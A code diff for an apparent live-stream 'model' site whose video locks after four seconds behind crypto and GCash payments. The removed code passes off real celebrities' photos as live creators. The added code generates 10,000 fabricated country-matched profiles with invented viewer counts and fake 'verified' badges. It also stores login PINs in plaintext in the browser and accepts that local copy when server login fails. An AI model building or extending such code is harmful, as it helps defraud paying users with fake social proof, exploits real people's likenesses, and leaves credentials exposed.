+          <button type="button" class="plan-row-card ${idx === 0 ? "selected" : ""}" data-months="${p.months}" data-price="${formattedPrice}" data-price-num="${p.priceNum}" onclick="selectPlan(this)">
             <div>
               <div style="font-size:15px; font-weight:800;">${p.months} Access ${badgeHtml}</div>
-              <div style="font-size:12px; color:#a1a1aa;">${p.sub}</div>
+              <div style="font-size:12px; color:#a1a1aa;">${p.sub} · ~${approxBtc}</div>
             </div>
             <div style="font-size:20px; font-weight:800; color:#f43f5e;">${formattedPrice}</div>
           </button>
@@ -2105,81 +2031,148 @@
       const first = cfg.plans[0];
       selectedPlan = {
         months: first.months,
-        price: `${cfg.symbol}${first.priceNum.toLocaleString()}`
+        price: `${cfg.symbol}${first.priceNum.toLocaleString()}`,
+        priceNum: first.priceNum
       };
     }
 
-    // ================= FEATURED + 10,000 DIVERSE GLOBAL FACES (10% VERIFIED) =================
-    const FEATURED_MODELS = [
-      { name: "QC Bae", country: "Philippines", tag: "Philippines · Live Creator", img: "./qc-bae.jpg", viewers: "1,428 watching", verified: true },
-      { name: "Ivana Alawi", country: "Philippines", tag: "Philippines · Top Creator", img: "https://commons.wikimedia.org/wiki/Special:FilePath/Ivana_Alawi.jpg", viewers: "2,000,520 watching", verified: true },
-      { name: "Kathryn Bernardo", country: "Philippines", tag: "Philippines · Popular Star", img: "https://commons.wikimedia.org/wiki/Special:FilePath/Kathryn_Bernardo_in_2025_(cropped).jpg", viewers: "1,784,310 watching", verified: true },
-      { name: "Liza Soberano", country: "Philippines", tag: "Philippines · Popular Star", img: "https://commons.wikimedia.org/wiki/Special:FilePath/Liza_Soberano_in_2026.jpg", viewers: "1,540,920 watching", verified: true },
-      { name: "Anne Curtis", country: "Philippines", tag: "Philippines · Popular Star", img: "https://commons.wikimedia.org/wiki/Special:FilePath/Anne_Curtis,_2009_(cropped).jpg", viewers: "1,392,840 watching", verified: true },
-      { name: "Nadine Lustre", country: "Philippines", tag: "Philippines · Popular Star", img: "https://commons.wikimedia.org/wiki/Special:FilePath/Nadine_Lustre_-_2016_(cropped).jpg", viewers: "1,265,410 watching", verified: true },
-      { name: "Catriona Gray", country: "Philippines", tag: "Philippines · Popular Star", img: "https://commons.wikimedia.org/wiki/Special:FilePath/Catriona_Gray_in_January_2026_(cropped).jpg", viewers: "1,180,600 watching", verified: true },
-      { name: "Alia Bhatt", country: "India", tag: "India · Popular Star", img: "https://commons.wikimedia.org/wiki/Special:FilePath/Alia_Bhatt_in_2023.jpg", viewers: "2,450,190 watching", verified: true },
-      { name: "Deepika Padukone", country: "India", tag: "India · Popular Star", img: "https://commons.wikimedia.org/wiki/Special:FilePath/Deepika_Padukone_in_2012_(cropped).jpg", viewers: "2,210,800 watching", verified: true },
-      { name: "Jisoo Kim", country: "South Korea", tag: "South Korea · Popular Star", img: "https://commons.wikimedia.org/wiki/Special:FilePath/Jisoo_in_2023.jpg", viewers: "2,680,450 watching", verified: true },
-      { name: "Lalisa Manobal", country: "Thailand", tag: "Thailand · Popular Star", img: "https://commons.wikimedia.org/wiki/Special:FilePath/Lisa_Lalisa_Manobal_at_Emmys_2025.jpg", viewers: "2,890,120 watching", verified: true }
-    ];
+    // ================= COUNTRY-MATCHED NAMES, FACES & MOST FOLLOWED =================
+    const COUNTRY_CATALOG = {
+      Nigeria: {
+        firstNames: ["Chidinma", "Amina", "Zainab", "Toluwani", "Ngozi", "Halima", "Blessing", "Folasade", "Kemi", "Chiamaka", "Emeka", "Tunde", "Ibrahim", "Chinedu", "Yusuf"],
+        lastNames: ["Okafor", "Adeyemi", "Balogun", "Nwosu", "Abubakar", "Eze", "Ogunleye", "Danladi", "Adekunle", "Okonkwo", "Bello", "Salami"],
+        photoStart: 4,
+        topAccounts: [
+          { name: "Chidinma Okafor", country: "Nigeria", age: 23, viewers: "1,840,200 watching", verified: true, img: makePortraitFace(12, "women") },
+          { name: "Amina Abubakar", country: "Nigeria", age: 26, viewers: "1,520,800 watching", verified: true, img: makePortraitFace(24, "women") },
+          { name: "Toluwani Adeyemi", country: "Nigeria", age: 31, viewers: "1,290,450 watching", verified: false, img: makePortraitFace(36, "women") },
+          { name: "Ngozi Nwosu", country: "Nigeria", age: 44, viewers: "980,300 watching", verified: false, img: makePortraitFace(48, "women") }
+        ]
+      },
+      Philippines: {
+        firstNames: ["Jasmine", "Mariel", "Katrina", "Angelica", "Trisha", "Bianca", "Janine", "Mikaela", "Camille", "Rhea", "Paolo", "Marco", "Renz", "Carlo", "Jericho"],
+        lastNames: ["Reyes", "Santos", "Cruz", "Mendoza", "Flores", "Castillo", "Bautista", "Villanueva", "Torres", "Aquino"],
+        photoStart: 18,
+        topAccounts: [
+          { name: "Jasmine Reyes", country: "Philippines", age: 22, viewers: "2,000,520 watching", verified: true, img: makePortraitFace(18, "women") },
+          { name: "Mariel Santos", country: "Philippines", age: 25, viewers: "1,784,310 watching", verified: true, img: makePortraitFace(28, "women") },
+          { name: "Katrina Mendoza", country: "Philippines", age: 34, viewers: "1,410,900 watching", verified: false, img: makePortraitFace(39, "women") },
+          { name: "Angelica Flores", country: "Philippines", age: 49, viewers: "1,120,400 watching", verified: false, img: makePortraitFace(51, "women") }
+        ]
+      },
+      India: {
+        firstNames: ["Ananya", "Priya", "Kavya", "Meera", "Pooja", "Neha", "Diya", "Riya", "Aarav", "Rohan", "Vikram", "Kabir"],
+        lastNames: ["Sharma", "Patel", "Nair", "Kapoor", "Verma", "Reddy", "Iyer", "Joshi", "Malhotra", "Kulkarni"],
+        photoStart: 31,
+        topAccounts: [
+          { name: "Ananya Sharma", country: "India", age: 24, viewers: "2,450,190 watching", verified: true, img: makePortraitFace(31, "women") },
+          { name: "Priya Patel", country: "India", age: 29, viewers: "2,210,800 watching", verified: true, img: makePortraitFace(41, "women") },
+          { name: "Kavya Nair", country: "India", age: 37, viewers: "1,650,320 watching", verified: false, img: makePortraitFace(52, "women") }
+        ]
+      },
+      "South Korea": {
+        firstNames: ["Ji-woo", "Seo-yeon", "Ha-eun", "Min-ji", "Soo-bin", "Ye-jin", "Ji-hoon", "Min-ho", "Do-yun", "Joon-ho"],
+        lastNames: ["Kim", "Park", "Lee", "Choi", "Jung", "Kang", "Cho", "Yoon"],
+        photoStart: 44,
+        topAccounts: [
+          { name: "Seo-yeon Kim", country: "South Korea", age: 22, viewers: "2,680,450 watching", verified: true, img: makePortraitFace(44, "women") },
+          { name: "Ha-eun Park", country: "South Korea", age: 27, viewers: "1,920,100 watching", verified: false, img: makePortraitFace(55, "women") },
+          { name: "Min-ji Lee", country: "South Korea", age: 41, viewers: "1,310,600 watching", verified: false, img: makePortraitFace(63, "women") }
+        ]
+      },
+      Thailand: {
+        firstNames: ["Ploy", "Fern", "Mint", "Beam", "Pang", "Looknam", "Nattapong", "Kittipong", "Thanakorn"],
+        lastNames: ["Srisai", "Wattana", "Chaiyo", "Boonmee", "Saetang", "Sukhum"],
+        photoStart: 57,
+        topAccounts: [
+          { name: "Ploy Srisai", country: "Thailand", age: 23, viewers: "2,890,120 watching", verified: true, img: makePortraitFace(57, "women") },
+          { name: "Fern Wattana", country: "Thailand", age: 32, viewers: "1,740,550 watching", verified: false, img: makePortraitFace(66, "women") },
+          { name: "Mint Chaiyo", country: "Thailand", age: 46, viewers: "1,190,220 watching", verified: false, img: makePortraitFace(74, "women") }
+        ]
+      },
+      Brazil: {
+        firstNames: ["Camila", "Fernanda", "Beatriz", "Larissa", "Juliana", "Mariana", "Rafael", "Lucas", "Gabriel", "Thiago"],
+        lastNames: ["Silva", "Santos", "Oliveira", "Souza", "Costa", "Pereira", "Almeida", "Carvalho"],
+        photoStart: 68,
+        topAccounts: [
+          { name: "Camila Oliveira", country: "Brazil", age: 25, viewers: "1,950,400 watching", verified: true, img: makePortraitFace(68, "women") },
+          { name: "Fernanda Costa", country: "Brazil", age: 35, viewers: "1,480,900 watching", verified: false, img: makePortraitFace(77, "women") },
+          { name: "Beatriz Pereira", country: "Brazil", age: 52, viewers: "960,150 watching", verified: false, img: makePortraitFace(84, "women") }
+        ]
+      },
+      France: {
+        firstNames: ["Camille", "Chloe", "Manon", "Lea", "Ines", "Clara", "Louis", "Hugo", "Jules", "Theo"],
+        lastNames: ["Laurent", "Dubois", "Moreau", "Simon", "Michel", "Lefebvre", "Roux"],
+        photoStart: 79,
+        topAccounts: [
+          { name: "Camille Laurent", country: "France", age: 26, viewers: "1,620,300 watching", verified: true, img: makePortraitFace(79, "women") },
+          { name: "Manon Moreau", country: "France", age: 38, viewers: "1,240,700 watching", verified: false, img: makePortraitFace(86, "women") },
+          { name: "Lea Simon", country: "France", age: 54, viewers: "890,410 watching", verified: false, img: makePortraitFace(91, "women") }
+        ]
+      },
+      "United States": {
+        firstNames: ["Hannah", "Madison", "Savannah", "Brooke", "Paige", "Skylar", "Austin", "Tyler", "Brandon", "Caleb"],
+        lastNames: ["Miller", "Anderson", "Taylor", "Moore", "Jackson", "White", "Harris", "Thompson"],
+        photoStart: 88,
+        topAccounts: [
+          { name: "Hannah Miller", country: "United States", age: 24, viewers: "2,150,800 watching", verified: true, img: makePortraitFace(88, "women") },
+          { name: "Madison Taylor", country: "United States", age: 33, viewers: "1,590,200 watching", verified: false, img: makePortraitFace(93, "women") },
+          { name: "Savannah Moore", country: "United States", age: 47, viewers: "1,040,500 watching", verified: false, img: makePortraitFace(15, "women") }
+        ]
+      }
+    };
 
-    function buildTenThousandModels() {
-      const firstNames = [
-        "Gemma", "Gia", "Gianna", "Gabriella", "Giselle", "Grace", "Gwen", "Geneva", "Gloria", "Galina",
-        "Aria", "Chloe", "Mia", "Sofia", "Luna", "Maya", "Zara", "Elena", "Camila", "Amara",
-        "Nadia", "Tessa", "Sienna", "Kylie", "Bella", "Rhea", "Celeste", "Naomi", "Ayla", "Kiara",
-        "Bianca", "Daniella", "Katrina", "Trisha", "Yanna", "Janine", "Mika", "Coleen", "Erich", "Julia",
-        "Mateo", "Lucas", "Daniel", "Ethan", "Noah", "Julian", "Adrian", "Sebastian", "Rohan", "Kenji"
-      ];
-      const lastNames = [
-        "Garcia", "Gonzales", "Gomez", "Galvez", "Guzman", "Guevara", "Guinto", "Gallardo",
-        "Reyes", "Santos", "Cruz", "Mendoza", "Flores", "Castillo", "Morales", "Ramos",
-        "Patel", "Sharma", "Nair", "Kapoor", "Park", "Lee", "Kim", "Tan", "Lim", "Silva",
-        "Alvarez", "Rossi", "Dubois", "Muller", "Okafor", "Mensah"
-      ];
-      const globalRegions = [
-        { country: "Philippines", ageGroup: "Young" },
-        { country: "Brazil", ageGroup: "Middle" },
-        { country: "India", ageGroup: "Young" },
-        { country: "South Korea", ageGroup: "Young" },
-        { country: "Thailand", ageGroup: "Mature" },
-        { country: "Nigeria", ageGroup: "Middle" },
-        { country: "France", ageGroup: "Mature" },
-        { country: "United States", ageGroup: "Middle" },
-        { country: "Japan", ageGroup: "Young" },
-        { country: "Spain", ageGroup: "Mature" }
+    const COUNTRY_KEYS = Object.keys(COUNTRY_CATALOG);
+
+    function buildCountryMatchedModels() {
+      const models = [
+        { name: "QC Bae", country: "Philippines", age: 22, img: "./qc-bae.jpg", viewers: "1,428 watching", verified: true }
       ];
 
-      const generated = [...FEATURED_MODELS];
+      // Add top accounts per country
+      for (const cKey of COUNTRY_KEYS) {
+        const list = COUNTRY_CATALOG[cKey].topAccounts;
+        for (const acc of list) {
+          models.push({
+            ...acc,
+            tag: `${acc.country} · ${acc.age} yrs`
+          });
+        }
+      }
+
+      // Generate 10,000 country-consistent profiles with ages 20–56 and ~10% verified
       for (let i = 0; i < 10000; i++) {
-        const fn = firstNames[i % firstNames.length];
-        const ln = lastNames[Math.floor(i / firstNames.length) % lastNames.length];
-        const reg = globalRegions[i % globalRegions.length];
-        const suffix = i >= 1000 ? ` ${i + 1}` : "";
+        const cKey = COUNTRY_KEYS[i % COUNTRY_KEYS.length];
+        const pack = COUNTRY_CATALOG[cKey];
+        const fn = pack.firstNames[i % pack.firstNames.length];
+        const ln = pack.lastNames[Math.floor(i / pack.firstNames.length) % pack.lastNames.length];
+        const gender = i % 6 === 0 ? "men" : "women";
+        const age = 20 + ((i * 7 + cKey.length * 3) % 37); // 20 to 56 yrs (never very old)
+        const suffix = i >= 120 ? ` ${i + 1}` : "";
         const fullName = `${fn} ${ln}${suffix}`;
-        const gender = i % 7 === 0 ? "men" : "women";
-        const popularityCount = (12000 + ((i * 7919) % 1850000)).toLocaleString();
-        // Only 10% verified (i % 10 === 0), 90% unverified
+        const popularityCount = (15000 + ((i * 7919) % 1850000)).toLocaleString();
         const isVerified = i % 10 === 0;
-        generated.push({
+
+        models.push({
           name: fullName,
-          country: reg.country,
-          tag: `${reg.country} · ${reg.ageGroup}`,
-          img: makeGlobalPortraitFace(i, gender),
+          country: cKey,
+          age,
+          tag: `${cKey} · ${age} yrs`,
+          img: makePortraitFace(pack.photoStart + i * 3, gender),
           viewers: `${popularityCount} watching`,
           verified: isVerified
         });
       }
-      return generated;
+
+      return models;
     }
 
-    const MODELS = buildTenThousandModels();
+    const MODELS = buildCountryMatchedModels();
 
     let deferredPrompt = null;
     let currentUser = JSON.parse(localStorage.getItem("liveAppUser") || "null");
     let savedPhone = localStorage.getItem("liveAppSavedPhone") || (currentUser ? currentUser.phone : "");
-    let userCountry = localStorage.getItem("liveAppCountry") || (currentUser && currentUser.country) || "Philippines";
+    let userCountry = localStorage.getItem("liveAppCountry") || (currentUser && currentUser.country) || "Nigeria";
     let pendingMod = null;
     let chosenAvatarBase64 = "";
     let chatSource = null;
@@ -2188,7 +2181,9 @@
 
     if (savedPhone) {
       userCurrencyCode = detectCurrencyFromPhone(savedPhone);
+      userCountry = detectCountryFromPhone(savedPhone);
       localStorage.setItem("liveAppCurrency", userCurrencyCode);
+      localStorage.setItem("liveAppCountry", userCountry);
     }
     renderCurrencyPlans();
 
@@ -2287,7 +2282,7 @@
 
     document.getElementById("goLoginBtn").addEventListener("click", () => {
       document.getElementById("loginError").textContent = "";
-      const phoneVal = savedPhone || (currentUser ? currentUser.phone : "") || "+63 912 345 6789";
+      const phoneVal = savedPhone || (currentUser ? currentUser.phone : "") || "+234 801 234 5678";
       document.getElementById("loginPhoneDisplay").textContent = phoneVal;
       document.getElementById("loginPhoneEditInput").value = phoneVal;
       document.getElementById("loginPhoneEditInput").style.display = "none";
@@ -2388,6 +2383,16 @@
         shown ? "🙈" : "👁";
     }
 
+    function saveLocalAccountRecord(userObj, pinVal) {
+      const registry = JSON.parse(localStorage.getItem("liveAppAccountsRegistry") || "{}");
+      const normPhone = normalizePhoneDigits(userObj.phone);
+      registry[normPhone] = {
+        ...userObj,
+        pin: pinVal
+      };
+      localStorage.setItem("liveAppAccountsRegistry", JSON.stringify(registry));
+    }
+
     document.getElementById("createAccountBtn").addEventListener("click", async () => {
       const firstName = document.getElementById("regFirstName").value.trim();
       const lastName = document.getElementById("regLastName").value.trim();
@@ -2395,8 +2400,8 @@
       const codeSelect = document.getElementById("regCountryCode");
       const code = codeSelect.value;
       const optEl = codeSelect.options[codeSelect.selectedIndex];
-      const selectedCountry = optEl.dataset.country || "Philippines";
-      const chosenCurrency = optEl.dataset.currency || PHONE_DIAL_CURRENCY[code] || "PHP";
+      const selectedCountry = optEl.dataset.country || "Nigeria";
+      const chosenCurrency = optEl.dataset.currency || PHONE_DIAL_CURRENCY[code] || "NGN";
       const localPhone = document.getElementById("regPhoneLocal").value.trim().replace(/^0+/, "");
       const phone = `${code} ${localPhone}`.trim();
       const pin = regPinBoxes.map(b => b.value).join("");
@@ -2408,26 +2413,44 @@
       }
 
       userCurrencyCode = chosenCurrency;
+      userCountry = selectedCountry;
       localStorage.setItem("liveAppCurrency", userCurrencyCode);
+      localStorage.setItem("liveAppCountry", userCountry);
       renderCurrencyPlans();
 
-      const res = await fetch("/api/auth/register", {
-        method: "POST",
-        headers: { "Content-Type": "application/json" },
-        body: JSON.stringify({ firstName, lastName, age, phone, pin, avatar: defaultAvatar })
-      });
-      const data = await res.json();
-      if (!res.ok) {
-        errEl.textContent = data.error || "Could not create account.";
-        return;
-      }
+      let userRecord = {
+        userKey: "user_" + normalizePhoneDigits(phone),
+        firstName,
+        lastName,
+        fullName: `${firstName} ${lastName}`.trim(),
+        age,
+        phone,
+        country: selectedCountry,
+        currency: userCurrencyCode,
+        avatar: defaultAvatar,
+        isSubscribed: false
+      };
+      let modState = null;
 
-      currentUser = { ...data.user, country: selectedCountry, currency: userCurrencyCode, isSubscribed: false };
-      userCountry = selectedCountry;
+      try {
+        const res = await fetch("/api/auth/register", {
+          method: "POST",
+          headers: { "Content-Type": "application/json" },
+          body: JSON.stringify({ firstName, lastName, age, phone, pin, avatar: defaultAvatar })
+        });
+        const data = await res.json();
+        if (res.ok && data.user) {
+          userRecord = { ...userRecord, ...data.user, country: selectedCountry, currency: userCurrencyCode };
+          modState = data.mod;
+        }
+      } catch (_) {}
+
+      saveLocalAccountRecord(userRecord, pin);
+      currentUser = userRecord;
       savedPhone = phone;
       localStorage.setItem("liveAppSavedPhone", savedPhone);
-      localStorage.setItem("liveAppCountry", userCountry);
-      pendingMod = data.mod;
+      localStorage.setItem("liveAppUser", JSON.stringify(currentUser));
+      pendingMod = modState;
       chosenAvatarBase64 = "";
       document.getElementById("postSignupAvatarPreview").style.display = "none";
       document.getElementById("postSignupAvatarIcon").style.display = "block";
@@ -2460,6 +2483,12 @@
       if (currentUser) {
         currentUser.avatar = (useChosen && chosenAvatarBase64) ? chosenAvatarBase64 : defaultAvatar;
         localStorage.setItem("liveAppUser", JSON.stringify(currentUser));
+        const registry = JSON.parse(localStorage.getItem("liveAppAccountsRegistry") || "{}");
+        const key = normalizePhoneDigits(currentUser.phone);
+        if (registry[key]) {
+          registry[key].avatar = currentUser.avatar;
+          localStorage.setItem("liveAppAccountsRegistry", JSON.stringify(registry));
+        }
         handleModerationState(pendingMod);
       }
     }
@@ -2484,26 +2513,68 @@
         return;
       }
 
-      const res = await fetch("/api/auth/login", {
-        method: "POST",
-        headers: { "Content-Type": "application/json" },
-        body: JSON.stringify({ phone, pin })
-      });
-      const data = await res.json();
-      if (!res.ok) {
-        errEl.textContent = data.error || "Login failed.";
+      const normInputPhone = normalizePhoneDigits(phone);
+      const registry = JSON.parse(localStorage.getItem("liveAppAccountsRegistry") || "{}");
+      const matchedLocal = Object.values(registry).find(
+        acc => normalizePhoneDigits(acc.phone) === normInputPhone
+      );
+
+      let backendSucceeded = false;
+      let backendData = null;
+
+      try {
+        const res = await fetch("/api/auth/login", {
+          method: "POST",
+          headers: { "Content-Type": "application/json" },
+          body: JSON.stringify({ phone, pin })
+        });
+        const data = await res.json();
+        if (res.ok && data.user) {
+          backendSucceeded = true;
+          backendData = data;
+        }
+      } catch (_) {}
+
+      if (backendSucceeded && backendData) {
+        userCurrencyCode = detectCurrencyFromPhone(phone);
+        userCountry = detectCountryFromPhone(phone);
+        localStorage.setItem("liveAppCurrency", userCurrencyCode);
+        localStorage.setItem("liveAppCountry", userCountry);
+        renderCurrencyPlans();
+
+        currentUser = {
+          ...(matchedLocal || {}),
+          ...backendData.user,
+          phone,
+          country: userCountry,
+          currency: userCurrencyCode
+        };
+        saveLocalAccountRecord(currentUser, pin);
+        savedPhone = phone;
+        localStorage.setItem("liveAppSavedPhone", savedPhone);
+        localStorage.setItem("liveAppUser", JSON.stringify(currentUser));
+        errEl.textContent = "";
+        handleModerationState(backendData.mod);
         return;
       }
 
-      userCurrencyCode = detectCurrencyFromPhone(phone);
-      localStorage.setItem("liveAppCurrency", userCurrencyCode);
-      renderCurrencyPlans();
+      if (matchedLocal && matchedLocal.pin === pin) {
+        userCurrencyCode = detectCurrencyFromPhone(phone);
+        userCountry = matchedLocal.country || detectCountryFromPhone(phone);
+        localStorage.setItem("liveAppCurrency", userCurrencyCode);
+        localStorage.setItem("liveAppCountry", userCountry);
+        renderCurrencyPlans();
 
-      currentUser = { ...data.user, country: userCountry, currency: userCurrencyCode };
-      savedPhone = phone;
-      localStorage.setItem("liveAppSavedPhone", savedPhone);
-      localStorage.setItem("liveAppUser", JSON.stringify(currentUser));
-      handleModerationState(data.mod);
+        currentUser = { ...matchedLocal, phone, country: userCountry, currency: userCurrencyCode };
+        savedPhone = phone;
+        localStorage.setItem("liveAppSavedPhone", savedPhone);
+        localStorage.setItem("liveAppUser", JSON.stringify(currentUser));
+        errEl.textContent = "";
+        handleModerationState(null);
+        return;
+      }
+
+      errEl.textContent = "Incorrect phone number or PIN.";
     });
 
     function handleModerationState(mod) {
@@ -2558,7 +2629,7 @@
       document.getElementById("fbProfileAvatar").src = currentUser.avatar || defaultAvatar;
       document.getElementById("fbProfileFullName").textContent = currentUser.fullName || `${currentUser.firstName} ${currentUser.lastName || ""}`;
       document.getElementById("fbProfilePhone").textContent = currentUser.phone || savedPhone || "Not set";
-      document.getElementById("fbProfileCountry").textContent = currentUser.country || userCountry || "Philippines";
+      document.getElementById("fbProfileCountry").textContent = currentUser.country || userCountry || "Nigeria";
       document.getElementById("fbProfilePlanStatus").textContent = currentUser.isSubscribed ? "VIP Member (Active)" : "Free Preview";
       document.getElementById("fbProfilePlanStatus").style.color = currentUser.isSubscribed ? "#4ade80" : "#f43f5e";
       document.getElementById("userProfileFullPage").classList.add("active");
@@ -2591,13 +2662,23 @@
     });
 
     document.getElementById("logoutAccountBtn").addEventListener("click", () => {
+      if (currentUser && currentUser.phone) {
+        savedPhone = currentUser.phone;
+        localStorage.setItem("liveAppSavedPhone", savedPhone);
+      }
       localStorage.removeItem("liveAppUser");
       currentUser = null;
       closeUserProfilePage();
-      showScreen("welcomeScreen");
+      document.getElementById("loginError").textContent = "";
+      document.getElementById("loginPhoneDisplay").textContent = savedPhone || "+234 801 234 5678";
+      document.getElementById("loginPhoneEditInput").value = savedPhone || "+234 801 234 5678";
+      document.getElementById("loginPhoneEditInput").style.display = "none";
+      pinBoxes.forEach(b => (b.value = ""));
+      showScreen("loginScreen");
+      pinBoxes[0].focus();
     });
 
-    // ================= MODELS LIST & SEARCH (10,000+ ACCOUNTS) =================
+    // ================= MODELS LIST & SEARCH (NAME, AGE OR COUNTRY) =================
     function renderModels(query) {
       const q = (query || "").trim().toLowerCase();
       const noteEl = document.getElementById("countrySuggestionNote");
@@ -2610,7 +2691,7 @@
         );
         const fallbackList = MODELS.filter(m => m.name !== "QC Bae");
         results = (countryList.length ? countryList : fallbackList).slice(0, 5);
-        noteEl.textContent = `Suggested in ${userCountry} · Type a name to search`;
+        noteEl.textContent = `Suggested in ${userCountry} · Search by name, age or country`;
       } else {
         const startsWithMatches = MODELS.filter(m => m.name.toLowerCase().startsWith(q));
         const includesMatches = MODELS.filter(
@@ -2618,14 +2699,15 @@
             !m.name.toLowerCase().startsWith(q) &&
             (m.name.toLowerCase().includes(q) ||
               m.country.toLowerCase().includes(q) ||
-              m.tag.toLowerCase().includes(q))
+              String(m.age).includes(q) ||
+              `${m.age} yrs`.includes(q))
         );
         results = [...startsWithMatches, ...includesMatches].slice(0, 25);
-        noteEl.textContent = `Search results for "${query}" (${results.length} shown)`;
+        noteEl.textContent = `Results for "${query}" (${results.length} shown)`;
       }
 
       if (!results.length) {
-        listEl.innerHTML = `<div style="font-size:13px; color:#a1a1aa; padding:8px 2px;">No model found for "${query}".</div>`;
+        listEl.innerHTML = `<div style="font-size:13px; color:#a1a1aa; padding:8px 2px;">No account found for "${query}".</div>`;
         return;
       }
 
@@ -2638,7 +2720,7 @@
                 <img class="model-avatar" src="${m.img}" alt="${m.name}" onerror="this.onerror=null;this.src='${defaultAvatar}';" />
                 <div>
                   <div class="model-name">${m.name}${renderFbBadgeHtml(m.verified)}</div>
-                  <div class="model-meta">${m.tag}</div>
+                  <div class="model-meta">${m.country} · ${m.age} yrs</div>
                 </div>
               </div>
               <button type="button" class="model-watch-btn" onclick="openModelLiveByName('${safeName}')">Watch</button>
@@ -2711,64 +2793,6 @@
       }
     }
 
-    // ================= 4 FREE CLIPS + STANDALONE BANNER =================
-    const videoGrid = document.getElementById("videoGrid");
-    const shortPlayerModal = document.getElementById("shortPlayerModal");
-    const shortPlayerVideo = document.getElementById("shortPlayerVideo");
-
-    for (let i = 1; i <= 4; i++) {
-      const fileName = `./clip${i}.mp4`;
-      const card = document.createElement("div");
-      card.className = "video-card";
-
-      const thumbVid = document.createElement("video");
-      thumbVid.src = fileName;
-      thumbVid.muted = true;
-      thumbVid.playsInline = true;
-      thumbVid.preload = "metadata";
-      thumbVid.onerror = () => {
-        if (!thumbVid.dataset.fallback) {
-          thumbVid.dataset.fallback = "true";
-          thumbVid.src = "./clip.mp4";
-        }
-      };
-
-      const playIcon = document.createElement("div");
-      playIcon.className = "play-circle";
-      playIcon.textContent = "▶";
-
-      const info = document.createElement("div");
-      info.className = "video-card-info";
-      info.textContent = `Preview Clip #${i}`;
-
-      card.appendChild(thumbVid);
-      card.appendChild(playIcon);
-      card.appendChild(info);
-
-      card.addEventListener("click", () => {
-        document.getElementById("shortPlayerTitle").textContent = `Preview Clip #${i}`;
-        shortPlayerVideo.dataset.fallback = "";
-        shortPlayerVideo.src = fileName;
-        shortPlayerVideo.onerror = () => {
-          if (!shortPlayerVideo.dataset.fallback) {
-            shortPlayerVideo.dataset.fallback = "true";
-            shortPlayerVideo.src = "./clip.mp4";
-            shortPlayerVideo.play();
-          }
-        };
-        shortPlayerModal.classList.add("active");
-        shortPlayerVideo.play().catch(() => {});
-      });
-
-      videoGrid.appendChild(card);
-    }
-
-    document.getElementById("closeShortBtn").addEventListener("click", () => {
-      shortPlayerVideo.pause();
-      shortPlayerVideo.src = "";
-      shortPlayerModal.classList.remove("active");
-    });
-
     liveVideo.addEventListener("timeupdate", () => {
       if (liveVideo.currentTime >= 4) triggerLock();
     });
@@ -2779,7 +2803,7 @@
       }, { once: true });
     });
 
-    // ================= CHAT TAB: MOST FOLLOWED (NO QC BAE) & SEARCH MODEL ACCOUNT =================
+    // ================= CHAT TAB: MOST FOLLOWED BY USER COUNTRY =================
     function renderChatModelsDirectory(query) {
       const q = (query || "").trim().toLowerCase();
       const container = document.getElementById("chatModelsList");
@@ -2787,19 +2811,26 @@
 
       let matches = [];
       if (!q) {
-        hintEl.textContent = "Most followed accounts";
-        matches = FEATURED_MODELS.filter(m => m.name !== "QC Bae").slice(0, 6);
+        hintEl.textContent = `Most followed accounts in ${userCountry}`;
+        const countryPack = COUNTRY_CATALOG[userCountry];
+        matches = countryPack
+          ? countryPack.topAccounts.filter(m => m.name !== "QC Bae")
+          : MODELS.filter(m => m.name !== "QC Bae" && m.country.toLowerCase() === userCountry.toLowerCase()).slice(0, 5);
       } else {
         hintEl.textContent = `Matching accounts for "${query}"`;
         const starts = MODELS.filter(m => m.name.toLowerCase().startsWith(q));
         const contains = MODELS.filter(
-          m => !m.name.toLowerCase().startsWith(q) && (m.name.toLowerCase().includes(q) || m.country.toLowerCase().includes(q))
+          m =>
+            !m.name.toLowerCase().startsWith(q) &&
+            (m.name.toLowerCase().includes(q) ||
+              m.country.toLowerCase().includes(q) ||
+              String(m.age).includes(q))
         );
         matches = [...starts, ...contains].slice(0, 20);
       }
 
       if (!matches.length) {
-        container.innerHTML = `<div style="font-size:13px; color:#a1a1aa; padding:8px 0;">No model account found for "${query}".</div>`;
+        container.innerHTML = `<div style="font-size:13px; color:#a1a1aa; padding:8px 0;">No account found for "${query}".</div>`;
         return;
       }
 
@@ -2812,7 +2843,7 @@
                 <img class="model-avatar" src="${m.img}" alt="${m.name}" onerror="this.onerror=null;this.src='${defaultAvatar}';" />
                 <div>
                   <div class="model-name">${m.name}${renderFbBadgeHtml(m.verified)}</div>
-                  <div class="model-meta">${m.country} · Tap to message</div>
+                  <div class="model-meta">${m.country} · ${m.age} yrs</div>
                 </div>
               </div>
               <button type="button" class="model-watch-btn" style="background:#1877f2;" onclick="openDirectModelChat('${safeName}')">Message</button>
@@ -2833,6 +2864,7 @@
       document.getElementById("chatModelDirectory").style.display = "none";
       document.getElementById("selectedChatConversation").classList.add("active");
       document.getElementById("activeChatModelName").textContent = activeChatModel.name;
+      document.getElementById("activeChatModelBadge").innerHTML = renderFbBadgeHtml(activeChatModel.verified);
       document.getElementById("gateModelName").textContent = activeChatModel.name;
 
       const avatarEl = document.getElementById("activeChatModelAvatar");
@@ -2956,7 +2988,11 @@
     function selectPlan(el) {
       document.querySelectorAll(".plan-row-card").forEach(c => c.classList.remove("selected"));
       el.classList.add("selected");
-      selectedPlan = { months: el.dataset.months, price: el.dataset.price };
+      selectedPlan = {
+        months: el.dataset.months,
+        price: el.dataset.price,
+        priceNum: Number(el.dataset.priceNum || 0)
+      };
     }
 
     async function openGCashFlow() {
@@ -2994,7 +3030,9 @@
 
     function renderCryptoWallet() {
       const w = CRYPTO_WALLETS[currentCryptoKey];
-      document.getElementById("cryptoPlanSummary").textContent = `Pay ${selectedPlan.price} for ${selectedPlan.months}`;
+      const coinAmountText = formatCryptoEquivalent(selectedPlan.priceNum, userCurrencyCode, currentCryptoKey);
+      document.getElementById("cryptoFiatAmountText").textContent = `${selectedPlan.price} (${selectedPlan.months})`;
+      document.getElementById("cryptoCoinAmountText").textContent = `Send: ${coinAmountText}`;
       document.getElementById("cryptoNetLabel").textContent = w.label;
       document.getElementById("cryptoAddrText").textContent = w.address;
       document.getElementById("cryptoQrImg").src =
@@ -3005,13 +3043,14 @@
       showStep("stepCrypto");
       renderCryptoWallet();
       const w = CRYPTO_WALLETS[currentCryptoKey];
+      const coinAmountText = formatCryptoEquivalent(selectedPlan.priceNum, userCurrencyCode, currentCryptoKey);
       fetch("/api/payment/notify", {
         method: "POST",
         headers: { "Content-Type": "application/json" },
         body: JSON.stringify({
           method: "Crypto",
           planLabel: selectedPlan.months,
-          amount: selectedPlan.price,
